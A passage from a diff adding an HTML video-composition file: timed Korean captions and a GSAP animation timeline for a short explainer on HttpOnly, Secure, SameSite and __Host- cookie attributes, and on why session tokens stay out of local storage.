+<div id="cap-combo-1" class="clip cap" data-start="85.912" data-duration="1.984" data-track-index="2"><span>속성을 함께 붙이라고 해요.</span></div>
+<div id="cap-combo-2" class="clip cap" data-start="87.896" data-duration="1.726" data-track-index="2"><span>시큐어로 에이치티티피에스에만,</span></div>
+<div id="cap-combo-3" class="clip cap" data-start="89.622" data-duration="1.269" data-track-index="2"><span>세임사이트 스트릭트로 다른</span></div>
+<div id="cap-combo-4" class="clip cap" data-start="90.890" data-duration="1.838" data-track-index="2"><span>사이트에서 시작된 요청엔 빼고,</span></div>
+<div id="cap-combo-5" class="clip cap" data-start="92.728" data-duration="2.691" data-track-index="2"><span>호스트 접두사로 범위를 이 호스트로 묶어요.</span></div>
+<div id="cap-store-0" class="clip cap" data-start="95.794" data-duration="1.990" data-track-index="2"><span>로그인 토큰을 로컬 스토리지에 두면,</span></div>
+<div id="cap-store-1" class="clip cap" data-start="97.784" data-duration="2.506" data-track-index="2"><span>엑스에스에스 한 번에 그대로 읽혀요.</span></div>
+<div id="cap-store-2" class="clip cap" data-start="100.290" data-duration="1.455" data-track-index="2"><span>그래서 오와스프는 세션 아이디를</span></div>
+<div id="cap-store-3" class="clip cap" data-start="101.745" data-duration="2.220" data-track-index="2"><span>웹 스토리지에 두지 말라고 해요.</span></div>
+<div id="cap-store-4" class="clip cap" data-start="103.966" data-duration="1.996" data-track-index="2"><span>대신 쿠키는 요청에 자동으로 실리니,</span></div>
+<div id="cap-store-5" class="clip cap" data-start="105.962" data-duration="1.315" data-track-index="2"><span>세임사이트 같은 씨에스알에프</span></div>
+<div id="cap-store-6" class="clip cap" data-start="107.277" data-duration="1.837" data-track-index="2"><span>대책도 함께 챙겨요.</span></div>
+<div id="cap-outro-0" class="clip cap" data-start="109.489" data-duration="1.493" data-track-index="2"><span>정리할게요.</span></div>
+<div id="cap-outro-1" class="clip cap" data-start="110.982" data-duration="1.996" data-track-index="2"><span>에이치티티피 온리는 자바스크립트에서</span></div>
+<div id="cap-outro-2" class="clip cap" data-start="112.978" data-duration="2.006" data-track-index="2"><span>쿠키를 숨기는 속성이에요.</span></div>
+<div id="cap-outro-3" class="clip cap" data-start="114.983" data-duration="1.511" data-track-index="2"><span>요청에는 그대로 실리고,</span></div>
+<div id="cap-outro-4" class="clip cap" data-start="116.495" data-duration="1.903" data-track-index="2"><span>서버만 붙일 수 있어요.</span></div>
+<div id="cap-outro-5" class="clip cap" data-start="118.398" data-duration="1.586" data-track-index="2"><span>엑스에스에스 자체는 못 막으니</span></div>
+<div id="cap-outro-6" class="clip cap" data-start="119.983" data-duration="1.894" data-track-index="2"><span>다른 방어와 함께 써요.</span></div>
+<div id="cap-outro-7" class="clip cap" data-start="121.877" data-duration="2.836" data-track-index="2"><span>시큐어, 세임사이트와 같이 붙여요.</span></div>
+<div id="cap-outro-8" class="clip cap" data-start="124.713" data-duration="2.128" data-track-index="2"><span>구독과 좋아요 부탁해요.</span></div>
+  <div class="bar"></div>
+  <audio id="vo" src="assets/narration.mp3" data-start="0" data-duration="127.84" data-track-index="0"></audio>
+</div>
+<script>
+const tl = gsap.timeline({ paused: true });
+const SP = 1.2;
+function enter(sel, t, dur) {
+  const items = document.querySelectorAll(sel + " .in");
+  const step = Math.min(0.9 / SP, (dur * 0.5) / Math.max(1, items.length));
+  items.forEach((el, i) => {
+    const at = Math.max(0, t - 0.1 / SP) + i * step;
+    tl.fromTo(el, { opacity: 0, y: 50 }, { opacity: 1, y: 0, duration: 0.5 / SP, ease: "power3.out" }, at);
+    el.querySelectorAll(".ln").forEach((ln, j) => {
+      tl.fromTo(ln, { opacity: 0, x: -30 }, { opacity: 1, x: 0, duration: 0.35 / SP, ease: "power2.out" }, at + (0.15 + j * 0.3) / SP);
+    });
+  });
+}
+enter("#sc-hook", 0.25, 18.216);
+tl.set(".prog i", {backgroundColor: "#26324a"}, 0);
+enter("#sc-problem", 18.841, 8.904);
+tl.set(".prog i", {backgroundColor: "#26324a"}, 18.716);
+tl.set(".prog i:nth-child(1)", {backgroundColor: "#f29111"}, 18.716);
+enter("#sc-xss", 28.12, 13.104);
+tl.set(".prog i", {backgroundColor: "#26324a"}, 27.995);
+tl.set(".prog i:nth-child(1)", {backgroundColor: "#f29111"}, 27.995);
+enter("#sc-set", 41.599, 10.632);
+tl.set(".prog i", {backgroundColor: "#26324a"}, 41.474);
+tl.set(".prog i:nth-child(2)", {backgroundColor: "#f29111"}, 41.474);
+enter("#sc-sent", 52.606, 9.84);
+tl.set(".prog i", {backgroundColor: "#26324a"}, 52.481);
+tl.set(".prog i:nth-child(2)", {backgroundColor: "#f29111"}, 52.481);
+enter("#sc-jsset", 62.821, 8.856);
+tl.set(".prog i", {backgroundColor: "#26324a"}, 62.696);
+tl.set(".prog i:nth-child(3)", {backgroundColor: "#f29111"}, 62.696);
+enter("#sc-limit", 72.052, 11.952);
+tl.set(".prog i", {backgroundColor: "#26324a"}, 71.927);
+tl.set(".prog i:nth-child(4)", {backgroundColor: "#f29111"}, 71.927);
+enter("#sc-combo", 84.379, 11.04);
+tl.set(".prog i", {backgroundColor: "#26324a"}, 84.254);
+tl.set(".prog i:nth-child(4)", {backgroundColor: "#f29111"}, 84.254);
+enter("#sc-store", 95.794, 13.32);
+tl.set(".prog i", {backgroundColor: "#26324a"}, 95.669);
+tl.set(".prog i:nth-child(5)", {backgroundColor: "#f29111"}, 95.669);
+enter("#sc-outro", 109.489, 17.352);
+tl.set(".prog i", {backgroundColor: "#26324a"}, 109.364);
+tl.to("#ex1", {backgroundColor: "#3a2a12", scale: 1.04, duration: 0.2}, 110.982);
+tl.to("#ex1", {backgroundColor: "#131c2e", scale: 1, duration: 0.2}, 114.983);
+tl.to("#ex2", {backgroundColor: "#3a2a12", scale: 1.04, duration: 0.2}, 114.983);
+tl.to("#ex2", {backgroundColor: "#131c2e", scale: 1, duration: 0.2}, 118.398);
+tl.to("#ex3", {backgroundColor: "#3a2a12", scale: 1.04, duration: 0.2}, 118.398);
+tl.to("#ex3", {backgroundColor: "#131c2e", scale: 1, duration: 0.2}, 121.877);
+tl.to("#ex4", {backgroundColor: "#3a2a12", scale: 1.04, duration: 0.2}, 121.877);
+tl.to("#ex4", {backgroundColor: "#131c2e", scale: 1, duration: 0.3}, 124.713 + 0.6);
+tl.fromTo(".bar", { scaleX: 0 }, { scaleX: 1, duration: 127.84, ease: "none" }, 0);
+window.__timelines = window.__timelines || {};
+window.__timelines["main"] = tl;
+tl.seek(0);
+</script>
+</body>
+</html>
